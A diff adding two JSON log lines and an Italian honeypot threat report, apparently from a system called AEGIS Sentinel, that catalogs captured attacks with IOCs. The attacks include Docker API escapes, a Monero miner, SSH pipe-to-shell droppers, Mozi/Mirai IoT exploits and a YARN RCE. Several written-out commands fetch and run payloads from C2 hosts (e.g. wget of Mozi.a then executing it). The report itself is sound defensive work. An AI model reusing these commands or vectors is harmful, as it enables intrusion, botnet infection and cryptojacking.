@@ -1,0 +1,184 @@
+"ts":"2026-12-02T01:15:04.494Z","ip":"195.20.19.69","user":"root","tool":"wget","url":"http://195.20.19.69/new.php?type=x86_64","cmd":"wget --no-check-certificate -q -T $T_LIMIT \"$SERVER_URL\" -O \"$target\""}
+{"ts":"2026-12-02T01:15:04.499Z","ip":"195.20.19.69","user":"root","tool":"curl","url":"http://195.20.19.69/new.php?type=x86_64","cmd":"curl -skL -m $T_LIMIT \"$SERVER_URL\" -o \"$target\""}
+
+
+
+Report Download & Deploy — AEGIS Sentinel
+Periodo: 2026-11-30 → 2026-12-02 (72h)
+Totale download/deploy catturati: 43 eventi reali (esclusi 3.128 recon ipinfo.io)
+IP unici: 18
+C2 identificati: 9
+
+1. Docker API Abuser (Porta 2375)
+1.1 — 45.234.138.141 ⚠️ ATTORRE AVANZATO
+Campo	Valore
+Data	2026-12-01 21:44 → 21:53 UTC
+Tentativi	18 (10 host escape + 8 deploy SCADA)
+Vettore	POST /containers/create con Binds: ["/:/host"], Privileged: true
+Image	alpine/busybox (escape) + fin-edge/scada-gateway:2.1.0, eclipse-mosquitto:2.0 (deploy "legittimo")
+Obiettivo	Leggere /host/etc/shadow e /host/root/.ssh
+Classificazione	Docker escape + SCADA targeting
+Nota	Ha enumerato i container SCADA finti e ha usato le stesse immagini per il deploy. Non è un bot.
+
+1.2 — 185.183.33.14 ⚠️ ATTORRE AVANZATO
+Campo	Valore
+Data	2026-12-02 16:47:35 → 16:47:42 UTC (7 secondi)
+Tentativi	4 container in 7s
+Vettori	1) alpine sleep 30 (test) → 2) Binds: /:/host + Privileged → 3) Binds: /:/hostfs + Privileged → 4) host PID + host Network + Privileged
+Classificazione	Docker escape scanner sistematico
+Nota	Stesso pattern di 45.234.138.141. Due attori diversi in 3 giorni = la 2375 è visibile e attraente.
+
+1.3 — 176.65.144.5 (Pfcloud, DE)
+Campo	Valore
+Data	12-01 21:44, 12-02 13:34, 12-02 14:01
+Tentativi	3 (pull + create)
+Image	metal3d/xmrig
+Pool	gulf.moneroocean.stream:10001
+Wallet	45zFhGRUgZNWPMMv7e6CLC6iZi9EmuauXd1nTGB4AXd1iZLc1NFLP44gk6agwoHR8piM1gULZvE7CeUopwzZpjNCRo4iaL5
+Rig-ID	80.225.94.87 (il tuo IP)
+Threads	2, CPU priority 2, RestartPolicy: always
+Classificazione	Cryptominer persistente
+Nota	Stesso /24 del Telnet brute-force (176.65.149.113). Ieri ha fatto 10 host escape + 8 deploy SCADA, oggi torna con il miner "standard".
+
+1.4 — 14.116.219.149
+Campo	Valore
+Data	2026-12-02 11:34
+Tentativi	1
+Image	ubuntu:18.04
+Cmd	/bin/bash
+Container ID	83f30097f384
+Classificazione	Docker probe / recon
+Nota	Semplice shell in container. Probabilmente un test di "Docker API aperta" prima di un deploy più complesso (non arrivato).
+
+2. SSH Dropper (wget/curl via shell)
+2.1 — 77.239.124.161 (RapidFox.ru /24)
+Campo	Valore
+Data	2026-12-02 10:08 → 10:13 UTC
+Tentativi	8 (alternando user root/admin)
+Comando	wget -qO - 217.154.33.106/teste
+C2	217.154.33.106 (path /teste)
+Vettore	Pipe-to-shell: wget -qO - URL | sh
+Classificazione	Generic dropper, pipe-to-shell
+Nota	Stesso /24 del bot Go (77.239.124.77). L'operatore fa sia brute-force SSH sia pipe-to-shell deploy.
+
+2.2 — 195.20.19.69
+Campo	Valore
+Data	2026-12-02 01:15
+Tentativi	2 (wget + curl fallback)
+Comando	wget --no-check-certificate -q -T $T_LIMIT "$SERVER_URL" -O "$target"
+URL	http://195.20.19.69/new.php?type=x86_64
+C2	195.20.19.69 (self, PHP script)
+Variabili	$T_LIMIT, $SERVER_URL, $target (non espanse nel log)
+Classificazione	Multi-arch dropper (C2 PHP)
+Nota	Il C2 serve binary in base al parametro type (x86_64, armv7, mips). Il bot ha già fatto uname -m → x86_64 → scarica il binary giusto.
+
+2.3 — Botnet Go (dropper multi-arch)
+IP	Loc	Eventi	Payload
+92.118.39.71	US (Dallas)	64	export PATH=...; uname=... (dropper inline)
+195.178.110.227	—	64	Stesso script
+92.118.39.64	US (Dallas)	8	Stesso script
+92.118.39.49	US (Dallas)	4	Stesso script
+80.94.92.55	—	4	Stesso script
+
+Campo	Valore
+Client	SSH-2.0-Go
+Pattern	5 nodi, 3 UUID distinti (3 run separate), 2 locazioni (Dallas, Cluj)
+C2	Inline (niente C2 separato)
+Classificazione	Botnet Go, dropper multi-arch coordinato
+Nota	Ieri: 3h di pre-flight senza deploy. Oggi (dopo fix): 144 eventi, full deploy.
+
+2.4 — 176.65.149.113 (Pfcloud, DE)
+Campo	Valore
+Data	2026-12-01 12:57
+Tentativi	2
+Vettore	Hadoop-YARN:8088 POST /ws/v1/cluster/apps
+Payload	application-name: get-shell
+Classificazione	YARN RCE (Hadoop)
+Nota	Stesso /24 del miner Docker (176.65.144.5). Stesso operatore, vettori diversi.
+
+3. IoT / Camera (Telnet, HTTP CGI, RTSP)
+3.1 — Mozi Botnet (Lahore, PK)
+IP	Data	CVE	Target	C2	Binary
+175.107.208.53	12-01 19:52	CVE-2017-18368	ZyXEL P660HN	175.107.208.53:47361	Mozi.m (ARM7)
+223.123.34.231	12-02 15:59	CVE-2020-27268	Netgear (setup.cgi)	223.123.34.231:38240	Mozi.m (ARM7)
+119.115.224.135	12-01	CVE-2020-27268	Netgear	119.115.224.135:33555	Mozi.m (ARM7)
+103.55.70.52	12-01 19:31	CVE-2020-27268	Netgear	192.168.1.1:8088*	Mozi.m
+103.82.122.34	12-01 20:24	CVE-2020-27268	Netgear	192.168.1.1:8088*	Mozi.m
+
+*192.168.1.1 = IP interno, probabilmente placeholder o errore nel payload
+
+Campo	Valore
+Pattern	Stesso operatore (Lahore, PK), 2 CVE diversi, stesso binary (Mozi.m)
+C2 = Attaccante	Sì (in 3 casi su 5)
+Classificazione	Mozi botnet polimorfa
+
+3.2 — Mirai (ARM7)
+IP	Data	Vettore	C2	Binary
+23.132.164.233	12-01 00:36	POST /cgi-bin/ViewLog.asp	31.56.209.34	SpaceDown/bin.arm7
+
+Campo	Valore
+User-Agent	r00ts3c-owned-you
+CVE	CVE-2017-18368 (CVSS 10.0, CISA KEV)
+Anti-forensics	rm -rf main_arm nel payload
+Classificazione	Mirai variant, RCE unauthenticated
+
+3.3 — 72.255.33.24 (Mozi "jaws")
+Campo	Valore
+Vettore	GET /shell?...
+C2	72.255.33.24:47412
+Binary	Mozi.a (ARM, variante "jaws")
+Comando	wget http://72.255.33.24:47412/Mozi.a; chmod 777 Mozi.a; /tmp/Mozi.a jaws
+Classificazione	Mozi variante "jaws"
+
+3.4 — 187.87.144.234 (Apache path traversal)
+Campo	Valore
+Vettore	GET /cgi-bin/.%2e/.../bin/sh
+C2	217.60.102.5 (HTTPS)
+Comando	wget -qO- https://217.60.102.5/sh
+Classificazione	Apache path traversal → RCE
+
+3.5 — 202.47.54.185 (Mirai/Mozi loader Telnet)
+Campo	Valore
+Data	12-02 (dopo fix echo -e)
+Tentativi	5 (bloccato su echo -e '\x49\x54\x42\x4c\x59\x58' prima del fix)
+Canary	ITBLYX
+Vettore	Telnet ARM (IPCAM-04)
+Stato	Primo deploy IoT catturato (dopo fix)
+Classificazione	Mirai/Mozi loader, Telnet ARM
+
+4. C2 Identificati (IOC)
+#	C2 IP	Porta	Famiglia        Binary	     Stato
+1	175.107.208.53	47361	Mozi (ZyXEL)	Mozi.m	Attivo
+2	223.123.34.231	38240	Mozi (Netgear)	Mozi.m	Attivo
+3	119.115.224.135	33555	Mozi (Netgear)	Mozi.m	Attivo
+4	72.255.33.24	47412	Mozi (jaws)	Mozi.a	Attivo
+5	217.60.102.5	443	Apache RCE	/sh	Attivo
+6	31.56.209.34	80	Mirai	SpaceDown/bin.arm7	Attivo
+7	217.154.33.106	80	Pipe-to-shell	/teste	Attivo
+8	195.20.19.69	80	Multi-arch	new.php?type=	Attivo
+9	192.168.1.1	8088	Mozi (placeholder?)	Mozi.m	Sospetto (IP interno)
+
+Wallet MoneroOcean:
+45zFhGRUgZNWPMMv7e6CLC6iZi9EmuauXd1nTGB4AXd1iZLc1NFLP44gk6agwoHR8piM1gULZvE7CeUopwzZpjNCRo4iaL5
+
+5. Riepilogo per Famiglia
+Famiglia	IP	Eventi	C2	Binary	Severity
+Docker escape (avanzato)	2	26	N/A (in-process)	N/A	CRITICAL
+Docker miner	1	3	MoneroOcean	metal3d/xmrig	High
+Botnet Go (multi-arch)	5	144	Inline	Dropper script	High
+Mozi (polimorfa)	5	5	4 C2	Mozi.m / Mozi.a	CRITICAL
+Mirai (r00ts3c)	1	1	1 C2	bin.arm7	CRITICAL
+Pipe-to-shell	1	8	1 C2	/teste	High
+Multi-arch (PHP)	1	2	1 C2	new.php	High
+Apache path traversal	1	1	1 C2	/sh	High
+YARN RCE	1	2	N/A	get-shell	High
+Mirai/Mozi Telnet (ITBLYX)	1	5+	TBD	TBD	High
+Docker probe	1	1	N/A	ubuntu:18.04	Medium
+
+6. Note
+C2 "192.168.1.1:8088" (103.55.70.52, 103.82.122.34): IP privato. Probabilmente il bot usa un placeholder e sostituisce a runtime, oppure il C2 è dietro un NAT. Non verificabile dall'esterno.
+45.234.138.141 e 185.183.33.14 non hanno C2 separato: l'attacco è in-process (il container stesso è il vettore). Non c'è un binary da tracciare, c'è un operatore.
+77.239.124.161 e 77.239.124.77 (bot Go di ieri) sono nello stesso /24 → stesso operatore, vettori diversi.
+176.65.144.5 e 176.65.149.113 sono nello stesso /24 Pfcloud → stesso hosting, probabilmente stesso operatore.
+I 5 nodi della Botnet Go (92.118.39.x + 195.178.110.227 + 80.94.92.55) sono coordinati da un C2 unico (stesso target, stesso timing, 3 UUID = 3 run).
+
